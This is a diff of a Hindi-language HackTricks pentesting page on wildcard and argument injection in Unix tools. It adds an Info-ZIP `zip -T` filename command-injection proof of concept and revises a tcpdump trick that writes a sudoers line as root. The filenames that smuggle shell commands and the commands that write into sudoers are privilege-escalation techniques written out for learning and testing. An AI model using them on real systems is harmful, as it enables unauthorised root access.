@@ -2,9 +2,11 @@
 
 {{#include ../../banners/hacktricks-training.md}}
 
-> वाइल्डकार्ड (जिसे *ग्लॉब* भी कहते हैं) **आर्ग्युमेंट इंजेक्शन** तब होता है, जब कोई विशेषाधिकार-प्राप्त स्क्रिप्ट `tar`, `chown`, `rsync`, `zip`, `7z`, … जैसे Unix बाइनरी को `*` जैसे बिना उद्धरण वाले वाइल्डकार्ड के साथ चलाती है।  
-> चूँकि शेल बाइनरी को निष्पादित करने से **पहले** वाइल्डकार्ड का विस्तार करता है, कार्यशील डायरेक्टरी में फ़ाइलें बना सकने वाला हमलावर ऐसी फ़ाइलनाम बना सकता है जो `-` से शुरू हों, ताकि उन्हें **डेटा के बजाय विकल्प** के रूप में समझा जाए, जिससे मनमाने फ़्लैग या यहाँ तक कि कमांड भी प्रभावी रूप से छिपाकर दिए जा सकते हैं।<sup>[[6]](#references)</sup>
-> इस पृष्ठ में 2023–2025 के लिए सबसे उपयोगी प्रिमिटिव, हालिया शोध और आधुनिक डिटेक्शन संकलित हैं।
+> वाइल्डकार्ड (जिसे *glob* भी कहते हैं) में **आर्ग्युमेंट इंजेक्शन** तब होता है, जब कोई विशेषाधिकार-प्राप्त स्क्रिप्ट किसी Unix बाइनरी, जैसे `tar`, `chown`, `rsync`, `zip`, `7z`, … को `*` जैसे बिना उद्धरण वाले वाइल्डकार्ड के साथ चलाती है।  
+> चूँकि शेल बाइनरी को चलाने से **पहले** वाइल्डकार्ड का विस्तार करता है, इसलिए कार्यशील निर्देशिका में फ़ाइलें बनाने में सक्षम हमलावर ऐसे फ़ाइलनाम बना सकता है जो `-` से शुरू हों, ताकि उन्हें **डेटा के बजाय विकल्प** के रूप में समझा जाए, और इस तरह मनमाने फ़्लैग या यहाँ तक कि कमांड भी चुपके से भेजे जा सकते हैं।<sup>[[6]](#references)</sup>
+> यह पृष्ठ 2026 तक के उपयोगी प्रिमिटिव और हालिया शोध को संकलित करता है।
+
+विशेषाधिकार-प्राप्त जॉब खोजने के लिए, [cron और systemd टाइमर](../processes-crontab-systemd-dbus/cron-and-systemd-timers.md) देखें। rsync से जुड़े डेमन-विशिष्ट जोखिमों के लिए, [rsync का पेनिट्रेशन परीक्षण](../../network-services-pentesting/873-pentesting-rsync.md) देखें।
 
 ## <span class="translation-source-anchor" id="chown--chmod"></span>फ़ाइल स्वामी बदलना / अनुमतियाँ बदलना
 
@@ -107,7 +109,24 @@ touch @root.txt                  # tells 7z to use root.txt as file list
 
 ## zip
 
-जब कोई एप्लिकेशन उपयोगकर्ता-नियंत्रित फ़ाइल नामों को `zip` तक पहुँचाता है—चाहे वाइल्डकार्ड के ज़रिए या `--` के बिना नामों की सूची बनाकर—तो दो बेहद व्यावहारिक तरीके उपलब्ध होते हैं।<sup>[[2]](#references)[[3]](#references)</sup>
+### <span class="translation-source-anchor" id="archive-name-injection-in-info-zip-zip--t"></span>Info-ZIP में आर्काइव-नाम इंजेक्शन `zip -T`
+
+एक अलग इनपुट-सिंक तब मौजूद होता है, जब विशेषाधिकार-प्राप्त रैपर **हमलावर द्वारा नामित आर्काइव की जाँच** `zip -T` से करता है—भले ही रैपर उस नाम को एक उद्धृत आर्ग्युमेंट के रूप में देता हो और `*` का विस्तार कभी न करता हो। प्रभावित Unix Info-ZIP बिल्ड, परीक्षक को चलाने के लिए इस्तेमाल किए गए कमांड में आर्काइव पाथनाम को इंटरपोलेट करते हैं। इसके बाद आर्काइव के **फ़ाइलनाम** में मौजूद शेल मेटाकैरेक्टर—न कि आर्काइव की कोई प्रविष्टि और न ही इंजेक्ट किया गया `-TT` विकल्प—रैपर की पहचान के अंतर्गत कोड चला सकते हैं।<sup>[[19]](#references)[[20]](#references)</sup>
+
+इंस्टॉल किए गए पैकेज की पैच स्थिति जाँचें: Debian ने `zip` 3.0-16 में इसे ठीक किया था, और विक्रेता के बैकपोर्ट में कोई दूसरा संस्करण हो सकता है। मूल रिपोर्ट के अनुसार macOS `zip` बिल्ड प्रभावित नहीं था।<sup>[[19]](#references)[[21]](#references)</sup>
+
+प्रभावित बिल्ड पर, डिस्पोज़ेबल टेस्ट डायरेक्टरी में यह अहानिकर जाँच एक ऐसा आर्काइव बनाती है जिसके शाब्दिक फ़ाइलनाम में शेल सिंटैक्स होता है, और फिर `zip -T` से उसकी जाँच करने को कहती है। मार्कर फ़ाइल यह दिखाती है कि परीक्षक कमांड को शेल ने इंटरप्रेट किया था; इसके लिए आर्काइव की सामग्री पर नियंत्रण **आवश्यक नहीं** है—बस एक वैध आर्काइव बनाने से अधिक कुछ नहीं।<sup>[[19]](#references)[[20]](#references)</sup>
+
+```bash
+printf 'test\n' > input.txt
+zip "';id >marker;'.zip" input.txt
+zip -T "';id >marker;'.zip"
+cat marker
+```
+
+### <span class="translation-source-anchor" id="option-looking-member-filenames"></span>विकल्प जैसे दिखने वाले सदस्य फ़ाइलनाम
+
+जब कोई एप्लिकेशन उपयोगकर्ता-नियंत्रित फ़ाइलनामों को `zip` को देता है (या तो वाइल्डकार्ड के ज़रिए या `--` के बिना नामों की गणना करके), तब दो अन्य व्यावहारिक प्रिमिटिव मौजूद होते हैं। इनके लिए आर्काइव पथनाम के बजाय *members* के रूप में दिए गए आर्ग्युमेंट पर नियंत्रण आवश्यक है।<sup>[[2]](#references)[[3]](#references)</sup>
 
 - टेस्ट हुक के ज़रिए RCE: `-T` “आर्काइव टेस्ट” सक्षम करता है और `-TT <cmd>` परीक्षक की जगह कोई भी प्रोग्राम चलाता है (लंबा विकल्प: `--unzip-command <cmd>`)। अगर आप ऐसे फ़ाइल नाम इंजेक्ट कर सकते हैं जो `-` से शुरू होते हों, तो फ़्लैग को अलग-अलग फ़ाइल नामों में बाँटें, ताकि शॉर्ट-ऑप्शन पार्सिंग काम करे।<sup>[[2]](#references)[[3]](#references)</sup>
 
@@ -260,10 +279,10 @@ sudo tcpdump -c10 -w/var/cache/captures/a/ -Z root \
   -F /var/cache/captures/filter.aaaaaaaa-aaaa-aaaa-aaaa-aaaaaaaaaaaa
 ```
 
-- `-r` के ज़रिए तैयार किया गया PCAP रीप्ले करके मनमानी सामग्री लिखें (उदाहरण के लिए, sudoers में एक लाइन जोड़ने के लिए)।<sup>[[3]](#references)[[18]](#references)</sup>
+- `-r` के माध्यम से तैयार कैप्चर को रीप्ले करके PCAP-संरचित लेखन करें। `-w` आउटपुट में बाइनरी PCAP हेडर शामिल होते हैं, इसलिए यह **सामान्य** सटीक-बाइट मनमाना लेखन नहीं है। sudoers जैसा टेक्स्ट उपभोक्ता हेडर को अमान्य सिंटैक्स मानकर अस्वीकार करने के बावजूद बाद की पेलोड लाइन स्वीकार कर सकता है; इस लेखन पर निर्भर होने से पहले उपभोक्ता के व्यवहार की पुष्टि करें।<sup>[[3]](#references)[[18]](#references)</sup>
 
 <details>
-<summary>ऐसा PCAP बनाएँ जिसमें सटीक ASCII पेलोड हो और उसे रूट के रूप में लिखें</summary>
+<summary>एम्बेड की गई sudoers लाइन वाला PCAP रीप्ले करें</summary>
 
 ```bash
 # On attacker box: craft a UDP packet stream that carries the target line
@@ -275,6 +294,7 @@ cat sudoers | nc -u 127.0.0.1 9001; kill %1
 sudo tcpdump -c10 -w/var/cache/captures/a/ -Z root \
   -r sudoers.pcap -w /etc/sudoers.d/1111-aaaa \
   -F /var/cache/captures/filter.aaaaaaaa-aaaa-aaaa-aaaa-aaaaaaaaaaaa
+# The output begins with PCAP bytes; validate the target parser before using it.
 ```
 
 </details>
@@ -288,6 +308,8 @@ sudo tcpdump -c10 -w/var/cache/captures/a/ -V /root/root.txt \
 ```
 
 ---
+
+
 
 ## <span class="translation-source-anchor" id="references"></span>संदर्भ
 
@@ -309,5 +331,7 @@ sudo tcpdump -c10 -w/var/cache/captures/a/ -V /root/root.txt \
 - [16] [Git configuration documentation](https://git-scm.com/docs/git-config)
 - [17] [OpenBSD `scp` मैनुअल](https://man.openbsd.org/scp)
 - [18] [tcpdump(8) मैनुअल](https://man7.org/linux/man-pages/man8/tcpdump.8.html)
-
+- [19] [Harry Sintonen - Info-ZIP टेस्ट विकल्प कमांड इंजेक्शन](https://sintonen.fi/advisories/infozip-test-option-command-injection.txt)
+- [20] [oss-security - Info-ZIP टेस्ट विकल्प कमांड इंजेक्शन का खुलासा](https://www.openwall.com/lists/oss-security/2026/08/14/1)
+- [21] [Debian - Info-ZIP कमांड इंजेक्शन सुधार](https://sources.debian.org/data/main/z/zip/3.0-16/debian/patches/fix-command-injection.patch)
 {{#include ../../banners/hacktricks-training.md}}
